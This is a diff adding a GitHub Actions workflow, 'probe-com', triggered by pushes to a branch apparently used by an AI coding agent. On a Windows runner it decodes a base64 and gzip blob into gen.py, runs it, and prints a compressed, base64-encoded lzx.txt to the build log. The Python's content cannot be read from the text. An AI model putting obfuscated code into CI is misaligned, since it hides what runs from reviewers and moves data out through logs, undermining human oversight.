@@ -1,0 +1,34 @@
+name: probe-com
+on:
+  push:
+    branches: [claude/project-thread-7t22ef]
+    paths: ['.github/workflows/probe-com.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: lzx
+        shell: bash
+        run: |
+          base64 -d <<'B64' | gunzip > gen.py
+          H4sICKUfL2sCA2dlbi5weQCVVUuP2zYQvvtXEAoMiI2iyl6/uo1O3QYosM0h3RRFbaOgJNpmV6IEioblLBaI95J7gByC3PtAUKDH
+          IH9HTZGf0RlS1tq7pwqgNB5+83FeHD8gGbvkMYtIvXtPzn/+Cb6/f/7z7/pmV+/e1Lt39e63+uXu33cfPn18X+/++OfDX59BuHn9
+          6dXHeve2fnnTEVmRK00Uk0meeaRcR4XKY16WHlm+EIVHIlby0QB2tFrHuqNI2ID9Z+bj9mhnk6ukhI2pw9JixRyPOBHX5rtkWWaE
+          hKdWA+4KyTWKGwEMG5QWimUchYzpeIUCwddMOvNOwhdE80q7kp52CDx4lOMYcbMSKScpl25JyWMiT2HzIXjox6tcxNw1nlEDVVyv
+          lSTl9FTOfS7jPOEuNeRG3JNHQB5tNWdKsa1L75wS2VOM1qLhtMiZVcPhrJpEs4rHsCYOedgkzC9YfOk6jwWE03o1DapeEHjk0dAj
+          QdUPUB4H5vOoj++gGi/s45Fe7yvzgIRIeOaUAj86WbpT5WM5YC25O6FoOkzwHZ/Mj+K28Aijt1HLXJQm7GPEIV9/OKJkkSvyCxGS
+          WJ2ktBNDT2ARrswBTpmxNHVOiduDeKamVCdBQOfUs/umuOUxYICBYBgm+Sf7X3vjQ/ONSDga93tgbOGIgFgNuo+SDWZ8qx0ec5h9
+          48EISCy6NzxEaCG3BjAGAFaUT2ZV0IPVh3UCa8Aip4WnuVwa+GQf0WhAyRcES9QWZ9w6cd3BNErIg0dc2/YeWUBXQdtCak1CfaF5
+          VrpNHyLW3Km5+YnmwiMJ0wwNuFxnXDHNXUty25F5AW26cK7Q/vpKXPtw28xdixzqbxSc4SIJ/dqe4LMCDJJ7FrZ3DBnqISTHT5KF
+          YWqJHP8Hrsk39kI/BdgFz4oUvAq7pQ/3fCYN4EyUl2dC8VjnattC/Ga3MQ9zuVfkWaFgAt3XiFxebAsewqS7v/M9z4A+7CbN1rNC
+          P4HcoFuhXKeN9ju5ONZ2SxgypEtcW5x9bXD0+L/mwoZfUmoTcjsffbWW7tRpBjDm5csn8D5K1twj8YrHl+GFWnMcoUm+1uEBx9m3
+          Pz59fn5OO6DHuQNT7f/2CU7/8E6hGocUllxxljRjDPIOHOYYG5olbvtLsyV0GJ7j3uWCN9ysW61tKkNID5sPwjADsVuSbkLa3AJz
+          O3I9M0gTuv9r8aPRoNlLIMsmEid9Ufm60ncaF+hp5z/I9FGS9QYAAA==
+          B64
+          python gen.py
+          echo BEGIN-lzx
+          gzip -9c lzx.txt | base64 -w 4000
+          echo END-lzx
